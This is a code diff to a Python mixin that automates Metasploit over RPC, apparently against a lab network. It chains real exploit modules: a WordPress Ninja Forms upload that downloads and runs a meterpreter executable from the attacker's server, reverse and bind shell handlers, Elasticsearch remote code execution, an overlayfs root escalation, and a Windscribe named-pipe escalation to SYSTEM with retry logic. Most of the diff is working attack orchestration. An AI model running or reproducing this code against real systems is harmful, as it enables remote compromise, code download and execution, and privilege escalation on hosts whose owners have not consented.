@@ -56,33 +56,32 @@ class MsfModuleMixin:
         return self.get_session_id(result, rhost)
 
     def exploit_wp_ninja_forms_unauthenticated_file_upload(self, rhost: str) -> str | None:
-        # The Ninja Forms unauthenticated upload yields PHP execution as the WAMP
-        # service account (NT AUTHORITY\LOCAL SERVICE); php/download_exec then pulls
-        # a Windows meterpreter exe (bind_tcp, LPORT 4444) onto the target and runs
-        # it. The exe is served by the attacker over HTTP (attacker/bootstrap.sh)
-        # because the lab has no internet, so the payload cannot come from a public
-        # URL. The exe was generated with
-        # `msfvenom -p windows/meterpreter/bind_tcp LPORT=4444 -f exe`.
-        # Run without a console: the console's options_str includes all default
-        # runoptions (~50 set commands), and MSF's console drops the payload line
-        # buried at the end, falling back to php/meterpreter/reverse_tcp.  The RPC
-        # execute() path passes the payload correctly.
-        self.run_module(
-                module_type = 'exploit',
-                module_name = 'multi/http/wp_ninja_forms_unauthenticated_file_upload',
-                module_params = {'RHOSTS': rhost, 'TARGETURI': '/wordpress/', 'FORM_PATH': 'index.php/king-of-hearts/', 'RPORT': '80', 'AllowNoCleanup': True},
-                payload_name = 'php/download_exec',
-                payload_params = {'URL': f'http://{self.lhost}:8000/windows_bind_meterpreter_4444.exe'},
-                run_with_console = False,
-        )
+        sessions_before = set(self.get_sessions().keys())
+        with self._handler_jobs_cleanup():
+            handler = self.client.modules.use('exploit', 'multi/handler')
+            payload = self.client.modules.use('payload', 'windows/x64/meterpreter_reverse_tcp')
+            payload['LHOST'] = self.lhost
+            payload['LPORT'] = 4444
+            handler.execute(payload=payload)
 
-        time.sleep(15)
-        return self._run_bind_handler(rhost, 'windows/meterpreter/bind_tcp', 4444)
+            self.run_module(
+                    module_type = 'exploit',
+                    module_name = 'multi/http/wp_ninja_forms_unauthenticated_file_upload',
+                    module_params = {'RHOSTS': rhost, 'TARGETURI': '/wordpress/', 'FORM_PATH': 'index.php/king-of-hearts/', 'RPORT': '80', 'AllowNoCleanup': True},
+                    payload_name = 'php/download_exec',
+                    payload_params = {'URL': f'http://{self.lhost}:8000/windows_x64_reverse_meterpreter_4444.exe'},
+                    run_with_console = False,
+            )
+
+            confirmed, _ = self._wait_for_new_session(
+                sessions_before,
+                match=lambda s: s.get('session_host') == rhost or s.get('target_host') == rhost,
+            )
+            return confirmed
 
     def _wait_for_new_session(
         self,
         sessions_before: set[str],
-        *,
         match: Callable[[dict[str, Any]], bool] | None = None,
         confirm: Callable[[str], bool] | None = None,
         attempts: int = 18,
@@ -107,9 +106,6 @@ class MsfModuleMixin:
         fallback: str | None = None
         for _ in range(attempts):
             time.sleep(delay)
-            # One snapshot per poll: reading get_sessions() repeatedly while
-            # filtering races a session closing mid-poll, which turned a dict
-            # index into a KeyError and crashed the caller.
             sessions = self.get_sessions()
             new_ids = set(sessions.keys()) - sessions_before
             if match is not None:
@@ -121,8 +117,6 @@ class MsfModuleMixin:
                     newest = str(sorted(matched, key=int)[-1])
                     return newest, newest
                 continue
-            # Prefer a host match, but probe every new session: the host fields can
-            # be blank right after a successful escalation, so confirm() decides.
             if matched:
                 fallback = str(sorted(matched, key=int)[-1])
             pool = matched or sorted(new_ids, key=int)
@@ -153,30 +147,6 @@ class MsfModuleMixin:
                 except Exception:
                     self.logger.debug('failed to stop handler job %s', jid, exc_info=True)
 
-    def _run_bind_handler(self, rhost: str, payload_name: str, lport: int, retries: int = 18, delay: int = 5) -> str | None:
-        """Attach a bind handler as a background job and return the new session id.
-
-        multi/handler run on the shared console falls back to the framework's
-        default payload, so the bind payload is configured on a job instead and we
-        poll the session list for the session it opens on ``rhost``.
-        """
-        sessions_before = set(self.get_sessions().keys())
-        with self._handler_jobs_cleanup():
-            handler = self.client.modules.use('exploit', 'multi/handler')
-            payload = self.client.modules.use('payload', payload_name)
-            payload['RHOST'] = rhost
-            payload['LPORT'] = lport
-            handler.execute(payload=payload)
-
-            confirmed, _ = self._wait_for_new_session(
-                sessions_before,
-                match=lambda s: s.get('session_host') == rhost or s.get('target_host') == rhost,
-                attempts=retries,
-                delay=delay,
-            )
-            return confirmed
-
-
     def exploit_elasticsearch_script_mvel_rce(self, rhost: str) -> str | None:
         result = self.run_module(
                 module_type = 'exploit',
@@ -204,7 +174,7 @@ class MsfModuleMixin:
         result = self.run_module(
                         module_type = 'exploit',
                         module_name = 'linux/local/overlayfs_priv_esc',
-                        module_params = {'SESSION': session_id, 'target': 0}, # TODO: target maybe needs to be a property
+                        module_params = {'SESSION': session_id, 'target': 0},
                         payload_name = 'linux/x86/shell/bind_tcp',
                         payload_params = {'RHOST': rhost, 'LPORT': 8181},
                 )
@@ -227,10 +197,6 @@ class MsfModuleMixin:
         return self.get_session_id(result, rhost)
 
     def _session_is_system(self, session_id: Any) -> bool:
-        # Confirm a candidate session is really SYSTEM, independent of the
-        # session_host/target_host fields (which MsfClient notes are populated
-        # unreliably right after a privilege escalation). `whoami` on the new
-        # session reports `nt authority\system` when the escalation worked.
         try:
             whoami = self.run_shell_command(session_id, 'whoami', os='windows')
         except Exception as exc:
@@ -239,25 +205,6 @@ class MsfModuleMixin:
         return 'nt authority\\system' in whoami.lower()
 
     def privesc_windscribe(self, rhost: str, session_id: Any) -> str | None:
-        # CVE-2018-11479: the Windscribe VPN client's WindscribeService runs as
-        # LocalSystem and exposes a named pipe (\\.\pipe\WindscribeService) that
-        # launches an attacker-supplied program without validating it, so any local
-        # user can run code as SYSTEM. It affects Windscribe before 1.82 (validated
-        # on 1.81.44); the host is exploitable purely because this outdated client
-        # is installed, not because of any misconfiguration. The module is x86-only,
-        # so it takes an x86 meterpreter payload, and it predates the
-        # AutoCheck/ForceExploit mixin, so SESSION is the only option it accepts.
-        #
-        # The named-pipe trigger is flaky: a single run lands a session only about
-        # half the time (the service does not always launch the payload), so fire
-        # it up to four times. Each attempt uses its own LPORT (8182-8185) and its
-        # reverse handler is left running until the whole routine ends, so a
-        # callback that arrives after an attempt's poll window still reaches a live
-        # listener instead of the closed port of a torn-down handler.
-
-        # The SYSTEM session lands on the same machine as the session we escalate
-        # from, so also match against that host: the post-privesc host fields are
-        # unreliable, and this gives a second thing to match on.
         before_sessions = self.get_sessions()
         parent_host = before_sessions.get(str(session_id), {}).get('session_host')
         target_hosts = {host for host in (rhost, parent_host) if host}
@@ -269,9 +216,6 @@ class MsfModuleMixin:
 
         confirmed: str | None = None
         fallback: str | None = None
-        # Keep every attempt's reverse handler alive until the whole routine ends
-        # -- a callback arriving after an attempt's poll window still finds a live
-        # listener -- then stop only the jobs this routine created.
         with self._handler_jobs_cleanup():
             for attempt in range(4):
                 lport = 8182 + attempt
@@ -305,9 +249,6 @@ class MsfModuleMixin:
         if confirmed:
             return confirmed
         if fallback is not None:
-            # A new session appeared on the target but whoami never confirmed
-            # SYSTEM (e.g. the command channel was unresponsive); hand it back
-            # rather than discard a probably-successful escalation.
             self.logger.warning('pe_windscribe: returning session %s without SYSTEM confirmation', fallback)
             return fallback
         return None
